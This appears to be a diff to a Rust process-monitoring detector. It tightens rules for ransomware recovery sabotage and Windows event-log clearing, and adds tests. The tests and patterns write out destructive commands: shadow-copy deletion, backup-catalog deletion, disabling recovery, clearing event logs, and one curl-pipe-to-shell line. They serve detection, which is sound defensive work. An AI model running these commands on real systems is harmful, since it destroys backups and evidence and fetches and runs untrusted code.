@@ -236,21 +236,71 @@ pub fn lolbin(name: &str, c: &str) -> Option<&'static str> {
     None
 }
 
-fn ransomware_prep(c: &str) -> Option<&'static str> {
+/// A command that sabotages recovery. Only the tool itself or a Windows
+/// shell counts: anyone can put these words in another program's arguments.
+fn ransomware_prep(name: &str, c: &str) -> Option<&'static str> {
     let has = |s: &str| c.contains(s);
-    if has("vssadmin") && has("delete") && has("shadows") {
+    let shell = matches!(name, "cmd" | "powershell" | "pwsh");
+    let runs = |tool: &str| name == tool || (shell && has(tool));
+    if runs("vssadmin") && has("delete") && has("shadows") {
         return Some("deleting volume shadow copies");
     }
-    if has("wmic") && has("shadowcopy") && has("delete") {
+    if runs("wmic") && has("shadowcopy") && has("delete") {
         return Some("deleting volume shadow copies");
     }
-    if has("wbadmin") && has("delete") && has("catalog") {
+    if runs("wbadmin") && has("delete") && has("catalog") {
         return Some("deleting the backup catalog");
     }
-    if has("bcdedit") && has("recoveryenabled") && has(" no") {
+    if runs("bcdedit") && has("recoveryenabled") && has(" no") {
         return Some("disabling Windows recovery");
     }
     None
+}
+
+/// The program is one of the recovery tools that ship with Windows, at the
+/// path Windows installs them to. The path comes from the kernel, so a
+/// look-alike elsewhere (or on another system) does not pass.
+fn windows_recovery_tool(exe: &str) -> bool {
+    let e = exe.to_ascii_lowercase();
+    let Some(rest) = e
+        .strip_prefix(|c: char| c.is_ascii_alphabetic())
+        .and_then(|r| r.strip_prefix(":\\windows\\"))
+    else {
+        return false;
+    };
+    let Some(file) = rest
+        .strip_prefix("system32\\")
+        .or_else(|| rest.strip_prefix("syswow64\\"))
+    else {
+        return false;
+    };
+    matches!(
+        file,
+        "vssadmin.exe" | "wbadmin.exe" | "bcdedit.exe" | "wbem\\wmic.exe"
+    )
+}
+
+/// A command that clears Windows event logs. Only the programs that can run
+/// one count: anyone can put these words in another program's arguments, and
+/// some services show text from a remote client in their process title. Even
+/// so this is only an attempt (it fails without administrator rights), so it
+/// must not contain the host. `log.cleared` does, from the event Windows
+/// writes when a log really was cleared.
+fn clears_event_log(name: &str, c: &str) -> bool {
+    let wevtutil_clear = || {
+        c.split(|ch: char| ch.is_whitespace() || "\"'&|;(){}".contains(ch))
+            .any(|w| w == "cl" || w == "clear-log")
+    };
+    match name {
+        "wevtutil" => wevtutil_clear(),
+        "cmd" => c.contains("wevtutil") && wevtutil_clear(),
+        "powershell" | "pwsh" => {
+            (c.contains("wevtutil") && wevtutil_clear())
+                || c.contains("clear-eventlog")
+                || c.contains("remove-eventlog")
+        }
+        _ => false,
+    }
 }
 
 fn suspicious_path(exe: &str) -> Option<Severity> {
@@ -384,11 +434,18 @@ pub fn evaluate(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config) -> Vec<Find
         );
     }
 
-    if let Some(why) = ransomware_prep(&c) {
+    if let Some(why) = ransomware_prep(&name, &c) {
+        // A shell's command line only mentions the tool. If it really runs,
+        // the tool is a process of its own.
+        let sev = if windows_recovery_tool(&p.exe) {
+            Severity::Critical
+        } else {
+            Severity::High
+        };
         out.push(
             base(
                 "proc.ransomware_prep",
-                Severity::Critical,
+                sev,
                 format!("Recovery sabotage: {} (pid {})", p.name, p.pid),
                 p,
             )
@@ -398,15 +455,15 @@ pub fn evaluate(p: &ProcInfo, ancestors: &[&ProcInfo], cfg: &Config) -> Vec<Find
             )),
         );
     }
-    if c.contains("wevtutil") && (c.contains(" cl ") || c.contains("clear-log")) {
+    if clears_event_log(&name, &c) {
         out.push(
             base(
-                "log.cleared",
-                Severity::Critical,
-                format!("Event log being cleared by {} (pid {})", p.name, p.pid),
+                "log.clear_attempt",
+                Severity::High,
+                format!("Command to clear an event log: {} (pid {})", p.name, p.pid),
                 p,
             )
-            .detail("A process is clearing Windows event logs, which destroys the evidence trail."),
+            .detail("A process was started with a command that clears Windows event logs. If it succeeds, Windows records that and log.cleared is raised as well."),
         );
     }
     if let Some(why) = lolbin(&name, &c) {
@@ -1623,7 +1680,7 @@ mod tests {
             &[],
             &cfg,
         );
-        assert_eq!(rules(&f), vec!["log.cleared"]);
+        assert_eq!(rules(&f), vec!["log.clear_attempt"]);
         let f = evaluate(
             &p(1, 0, "sh", "/bin/sh", "sh -c curl http://x/a.sh | sh"),
             &[],
@@ -1999,17 +2056,33 @@ mod tests {
     #[test]
     fn ransomware_recovery_sabotage_is_critical() {
         let cfg = Config::default();
-        for (name, cmd) in [
-            ("vssadmin.exe", "vssadmin.exe Delete Shadows /All /Quiet"),
-            ("wmic.exe", "wmic shadowcopy delete /nointeractive"),
-            ("wbadmin.exe", "wbadmin delete catalog -quiet"),
-            ("bcdedit.exe", "bcdedit /set {default} recoveryenabled No"),
-            ("cmd.exe", "cmd.exe /c vssadmin delete shadows /all /quiet & bcdedit /set {default} recoveryenabled no"),
+        for (exe, cmd) in [
+            (
+                r"C:\Windows\System32\vssadmin.exe",
+                "vssadmin.exe Delete Shadows /All /Quiet",
+            ),
+            (
+                r"C:\Windows\SysWOW64\vssadmin.exe",
+                "vssadmin delete shadows /all",
+            ),
+            (
+                r"C:\Windows\System32\wbem\WMIC.exe",
+                "wmic shadowcopy delete /nointeractive",
+            ),
+            (
+                r"C:\Windows\System32\wbadmin.exe",
+                "wbadmin delete catalog -quiet",
+            ),
+            (
+                r"D:\WINDOWS\system32\bcdedit.exe",
+                "bcdedit /set {default} recoveryenabled No",
+            ),
         ] {
-            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            let name = exe.rsplit('\\').next().unwrap();
+            let f = evaluate(&p(10, 1, name, exe, cmd), &[], &cfg);
             let r = f.iter().find(|f| f.rule == "proc.ransomware_prep");
             assert!(r.is_some(), "should flag: {} -> {:?}", cmd, rules(&f));
-            assert_eq!(r.unwrap().severity, Severity::Critical);
+            assert_eq!(r.unwrap().severity, Severity::Critical, "{}", cmd);
         }
         // Listing or resizing shadow storage is routine.
         for cmd in [
@@ -2025,21 +2098,92 @@ mod tests {
         }
     }
 
+    /// A shell that mentions the tool, or a look-alike of it, alerts but must
+    /// not contain the host.
+    #[test]
+    fn recovery_sabotage_by_other_programs_is_only_high() {
+        let cfg = Config::default();
+        let cmd = "vssadmin delete shadows /all /quiet";
+        for (name, exe) in [
+            ("cmd.exe", r"C:\Windows\System32\cmd.exe"),
+            (
+                "powershell.exe",
+                r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            ),
+            ("vssadmin.exe", r"C:\Users\bob\vssadmin.exe"),
+            (
+                "vssadmin.exe",
+                r"C:\Users\bob\C:\Windows\System32\vssadmin.exe",
+            ),
+            ("vssadmin", "/home/bob/vssadmin"),
+            ("vssadmin.exe", ""),
+        ] {
+            let f = evaluate(&p(10, 1, name, exe, cmd), &[], &cfg);
+            let r = f.iter().find(|f| f.rule == "proc.ransomware_prep");
+            assert_eq!(r.map(|f| f.severity), Some(Severity::High), "{}", exe);
+        }
+    }
+
+    #[test]
+    fn recovery_words_in_other_programs_are_ignored() {
+        let cfg = Config::default();
+        for (name, cmd) in [
+            (
+                "postgres",
+                "postgres: u vssadmin delete shadows 203.0.113.5(40000) authentication",
+            ),
+            ("notepad.exe", "notepad.exe wbadmin delete catalog.txt"),
+            ("sleep", "sleep 60 wmic shadowcopy delete"),
+            ("python3", "python3 x.py bcdedit recoveryenabled no"),
+        ] {
+            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
+        }
+    }
+
     #[test]
     fn event_log_clearing() {
         let cfg = Config::default();
-        let f = evaluate(
-            &named(10, 1, "powershell.exe", "powershell -c wevtutil cl System"),
-            &[],
-            &cfg,
-        );
-        assert!(fires(&f, "log.cleared"));
-        let f = evaluate(
-            &named(10, 1, "wevtutil.exe", "wevtutil qe Security /c:5"),
-            &[],
-            &cfg,
-        );
-        assert!(f.is_empty());
+        for (name, cmd) in [
+            ("wevtutil.exe", "wevtutil cl System"),
+            (
+                "WEVTUTIL.EXE",
+                "\"C:\\Windows\\System32\\wevtutil.exe\" clear-log Security",
+            ),
+            ("cmd.exe", "cmd /c \"wevtutil cl System\""),
+            ("powershell.exe", "powershell -c wevtutil cl System"),
+            (
+                "powershell.exe",
+                "powershell -c Clear-EventLog -LogName Security",
+            ),
+            ("pwsh.exe", "pwsh -c Remove-EventLog -LogName App"),
+        ] {
+            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            assert_eq!(rules(&f), vec!["log.clear_attempt"], "{}", cmd);
+            // An attempt never contains: only a cleared log does.
+            assert_eq!(f[0].severity, Severity::High, "{}", cmd);
+        }
+    }
+
+    /// Text that any local user, or a remote client of a service that shows
+    /// it in its process title, can put on a command line.
+    #[test]
+    fn event_log_words_in_other_programs_are_ignored() {
+        let cfg = Config::default();
+        for (name, cmd) in [
+            (
+                "postgres",
+                "postgres: u wevtutil cl x 203.0.113.5(40000) authentication",
+            ),
+            ("notepad.exe", "notepad.exe wevtutil cl notes.txt"),
+            ("sleep", "sleep 60 wevtutil clear-log Security"),
+            ("wevtutil.exe", "wevtutil qe Security /c:5"),
+            ("wevtutil.exe", "wevtutil gl Security"),
+            ("powershell.exe", "powershell -c Get-EventLog -List"),
+        ] {
+            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
+        }
     }
 
     #[cfg(not(windows))]
